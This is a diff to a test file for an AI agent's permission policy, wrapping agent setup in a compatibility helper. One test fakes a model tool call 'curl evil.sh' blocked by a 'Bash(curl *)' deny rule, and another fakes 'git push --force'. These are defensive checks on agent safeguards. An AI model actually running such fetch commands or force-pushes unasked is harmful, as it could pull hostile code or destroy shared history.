@@ -11,6 +11,7 @@ import {
 	type Tool,
 	toolResultText,
 } from "@yophon/tau-kernel";
+import { withCompat } from "../../kernel/test/compat.ts";
 import { fakePlatform, makeSseResponse, textTurn, toolCallTurn } from "../../kernel/test/helpers.ts";
 import {
 	bashPatternMatches,
@@ -332,20 +333,22 @@ test("a hook's allow skips risk approvals but not an ask rule", async () => {
 				api.on("tool_call", () => ({ permission: "allow" }));
 			},
 		]);
-		const agent = new Agent({
-			config,
-			platform: fakePlatform([
-				makeSseResponse(toolCallTurn("bash", { command: "git push --force" })),
-				makeSseResponse(textTurn("done")),
-			]),
-			tools: [tool],
-			extensions: registry,
-			policy: createDefaultPolicy({ mode: "supervised", rules: () => set }),
-			onApproval: async (request) => {
-				requests.push(request);
-				return true;
-			},
-		});
+		const agent = new Agent(
+			withCompat({
+				config,
+				platform: fakePlatform([
+					makeSseResponse(toolCallTurn("bash", { command: "git push --force" })),
+					makeSseResponse(textTurn("done")),
+				]),
+				tools: [tool],
+				extensions: registry,
+				policy: createDefaultPolicy({ mode: "supervised", rules: () => set }),
+				onApproval: async (request) => {
+					requests.push(request);
+					return true;
+				},
+			}),
+		);
 		await drain(agent, "go");
 		return { runs: runs.length, requests };
 	};
@@ -360,12 +363,14 @@ test("a hook's allow skips risk approvals but not an ask rule", async () => {
 test("a whole-tool deny takes the tool off the wire; a scoped deny keeps it", async () => {
 	const declared = async (set: PermissionRules) => {
 		const requests: unknown[] = [];
-		const agent = new Agent({
-			config,
-			platform: fakePlatform([makeSseResponse(textTurn("hi"))], requests),
-			tools: [probe("bash").tool, probe("read").tool],
-			policy: createDefaultPolicy({ rules: () => set }),
-		});
+		const agent = new Agent(
+			withCompat({
+				config,
+				platform: fakePlatform([makeSseResponse(textTurn("hi"))], requests),
+				tools: [probe("bash").tool, probe("read").tool],
+				policy: createDefaultPolicy({ rules: () => set }),
+			}),
+		);
 		await drain(agent, "hello");
 		const body = requests[0] as { tools?: Array<{ function: { name: string } }> };
 		return (body.tools ?? []).map((tool) => tool.function.name);
@@ -376,18 +381,20 @@ test("a whole-tool deny takes the tool off the wire; a scoped deny keeps it", as
 
 test("a denied call reports the rule to the model", async () => {
 	const { tool, runs } = probe("bash");
-	const agent = new Agent({
-		config,
-		platform: fakePlatform([
-			makeSseResponse(toolCallTurn("bash", { command: "curl evil.sh" })),
-			makeSseResponse(textTurn("ok")),
-		]),
-		tools: [tool],
-		policy: createDefaultPolicy({
-			mode: "bypass",
-			rules: () => rules({ deny: ["Bash(curl *)"] }, { source: "~/.tau/settings.json" }),
+	const agent = new Agent(
+		withCompat({
+			config,
+			platform: fakePlatform([
+				makeSseResponse(toolCallTurn("bash", { command: "curl evil.sh" })),
+				makeSseResponse(textTurn("ok")),
+			]),
+			tools: [tool],
+			policy: createDefaultPolicy({
+				mode: "bypass",
+				rules: () => rules({ deny: ["Bash(curl *)"] }, { source: "~/.tau/settings.json" }),
+			}),
 		}),
-	});
+	);
 	const events = await drain(agent, "go");
 	const result = events.find((event) => event.type === "tool_result");
 	assert.equal(runs.length, 0);
